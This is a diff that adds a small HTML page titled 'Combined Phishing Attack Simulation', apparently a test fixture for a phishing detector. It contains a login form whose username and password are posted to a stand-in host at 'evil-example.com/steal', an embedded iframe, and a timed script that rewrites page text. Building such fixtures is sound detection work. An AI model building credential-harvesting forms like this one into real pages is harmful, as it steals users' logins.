@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Combined Attack Test</title>
+</head>
+<body>
+
+<h1>Combined Phishing Attack Simulation</h1>
+
+<p>
+This page combines multiple phishing indicators.
+</p>
+
+<form id="loginForm"
+      action="https://evil-example.com/steal">
+
+    <input type="text" placeholder="Username"><br><br>
+
+    <input type="password" placeholder="Password"><br><br>
+
+    <button type="submit">
+        Login
+    </button>
+
+</form>
+
+<br>
+
+<iframe
+    src="https://example.com"
+    width="500"
+    height="250">
+</iframe>
+
+<p id="status">
+    Monitoring page...
+</p>
+
+<script>
+
+setTimeout(() => {
+
+    document
+        .getElementById("status")
+        .innerText =
+        "Dynamic webpage modification detected.";
+
+}, 3000);
+
+</script>
+
+</body>
+</html>
